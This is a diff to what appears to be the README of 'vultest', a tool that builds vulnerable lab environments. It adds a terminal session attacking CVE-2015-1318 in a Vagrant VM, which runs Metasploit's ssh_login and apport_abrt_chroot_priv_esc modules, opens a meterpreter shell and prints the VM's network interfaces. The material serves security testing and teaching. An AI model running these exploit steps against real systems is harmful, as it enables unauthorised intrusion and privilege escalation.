@@ -495,8 +495,77 @@ meterpreter > exit
 ```
 
 ### Local attack, CVE-2015-1318 as an example
-![Local attack, CVE-2015-1318](https://user-images.githubusercontent.com/19908215/74098232-27324580-4b59-11ea-9cea-74338bbb1372.png)
+```
+❯ ./vultest                                                                                                                                                 水  4/ 1 19:58:51 2020
+ __  __     __  __      __         ______    ____       ____        ______
+/\ \/\ \   /\ \/\ \    /\ \       /\__  _\  /\  _`\    /\  _`\     /\__  _\
+\ \ \ \ \  \ \ \ \ \   \ \ \      \/_/\ \/  \ \ \_\_\  \ \,\_\_\   \/_/\ \/
+ \ \ \ \ \  \ \ \ \ \   \ \ \  __    \ \ \   \ \  _\_   \/_\__ \      \ \ \
+  \ \ \_/ \  \ \ \_\ \   \ \ \_\ \    \ \ \   \ \ \_\ \   /\ \_\ \     \ \ \
+   \ `\___/   \ \_____\   \ \____/     \ \_\   \ \____/   \ `\____\     \ \_\
+    `\/__/     \/_____/    \/___/       \/_/    \/___/     \/_____/      \/_/
 
+
+vultest > set TESTDIR /Users/redsloop/local-vulenv
+[*] testdir => /Users/redsloop/local-vulenv
+vultest > test CVE-2015-1318
+Vulnerability environment list
++--+-------------+
+|id|vulenv name  |
++--+-------------+
+|1 |CVE-2015-1318|
++--+-------------+
+Select an id for testing vulnerability envrionment? CVE-2015-1318
+[*] Create vulnerability environment
+Do you select a vagrant image in local? no
+Do you select a vagrant image in Vagrant Cloud? no
+[+] Start up
+CVE-2015-1318 > exploit
+[*] Change value of ATTACKHOST
+[*] ATTACKHOST => 192.168.177.177
+[*] Exploit attack
+[+] auxiliary/scanner/ssh/ssh_login
+[+] exploit/linux/local/apport_abrt_chroot_priv_esc
+[*] Brake into target machine
+meterpreter > ipconfig
+
+Interface  1
+============
+Name         : lo
+Hardware MAC : 00:00:00:00:00:00
+MTU          : 65536
+Flags        : UP,LOOPBACK
+IPv4 Address : 127.0.0.1
+IPv4 Netmask : 255.0.0.0
+IPv6 Address : ::1
+IPv6 Netmask : ffff:ffff:ffff:ffff:ffff:ffff::
+
+
+Interface  2
+============
+Name         : eth0
+Hardware MAC : 08:00:27:3e:b7:7c
+MTU          : 1500
+Flags        : UP,BROADCAST,MULTICAST
+IPv4 Address : 10.0.2.15
+IPv4 Netmask : 255.255.255.0
+IPv6 Address : fe80::a00:27ff:fe3e:b77c
+IPv6 Netmask : ffff:ffff:ffff:ffff::
+
+
+Interface  3
+============
+Name         : eth1
+Hardware MAC : 08:00:27:d4:c0:71
+MTU          : 1500
+Flags        : UP,BROADCAST,MULTICAST
+IPv4 Address : 192.168.177.177
+IPv4 Netmask : 255.255.255.0
+IPv6 Address : fe80::a00:27ff:fed4:c071
+IPv6 Netmask : ffff:ffff:ffff:ffff::
+
+meterpreter > exit
+```
 
 ## Report the test
 ```
